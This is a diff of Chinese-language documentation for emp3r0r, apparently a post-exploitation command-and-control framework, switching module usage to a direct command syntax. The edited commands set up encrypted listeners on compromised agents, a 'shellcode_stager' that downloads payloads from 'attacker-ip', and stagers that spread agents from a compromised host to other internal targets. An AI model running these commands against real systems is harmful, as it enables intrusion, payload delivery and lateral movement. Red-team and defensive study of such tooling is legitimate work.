@@ -106,20 +106,14 @@ go build -o listener
 
 **使用示例：**
 
-在 emp3r0r 控制台中：
+在 emp3r0r 控制台中，直接使用模块的字面名称：
 
 ```bash
 # 选择已沦陷的 agent
 target <agent_id>
 
-# 配置并运行监听器模块
-use listener
-set payload /tmp/agent              # 已沦陷主机上的 agent 二进制路径
-set listener http_aes_compressed    # 或 tcp_aes_compressed, udp_aes_compressed
-set port 8080
-set compression on
-set passphrase my_secret_key
-run
+# 直接运行监听器模块
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
 ```
 
 ## 4. 推荐的隐蔽部署：shellcode_stager
@@ -128,10 +122,7 @@ run
 
 1.  **准备**：在控制台中配置 `shellcode_stager`：
     ```bash
-    use shellcode_stager
-    set DOWNLOAD_HOST attacker-ip
-    set DOWNLOAD_PORT 8080
-    run
+    shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080
     ```
 2.  **监听器设置**：确保运行匹配的独立监听器（例如 `emp3r0r-listener --type http --port 8080`）。
 3.  **部署**：将 stager（可执行文件或 `.so`）传输到目标。
@@ -166,14 +157,7 @@ chmod +x agent
 
 ```bash
 # 在 emp3r0r 控制台
-use stager
-set DOWNLOAD_HOST <compromised-host-ip>
-set DOWNLOAD_PORT 8080
-set DOWNLOAD_PATH /
-set DOWNLOAD_KEY my_secret_key
-# 匹配在 agent 上配置的监听器类型
-set LISTENER_TYPE http  # 或 tcp, udp
-run
+stager --DOWNLOAD_HOST <compromised-host-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --LISTENER_TYPE http
 ```
 
 3. 将 stager 部署到其他内部目标，它们将从已沦陷主机下载
@@ -194,20 +178,14 @@ target <agent_tag>
 
 ## 7. 后渗透
 
-选择 agent 后，您可以使用各种模块执行任务。
+选择 agent 后，您可以直接使用模块的字面名称执行任务。
 
 ```bash
-# 列出可用模块
+# 列出可用模块命令
 ls_modules
 
-# 使用模块
-use <module_name>
-
-# 设置模块选项
-set <option> <value>
-
-# 运行模块
-run
+# 直接运行模块
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
 ```
 
 - **内存辅助功能**：
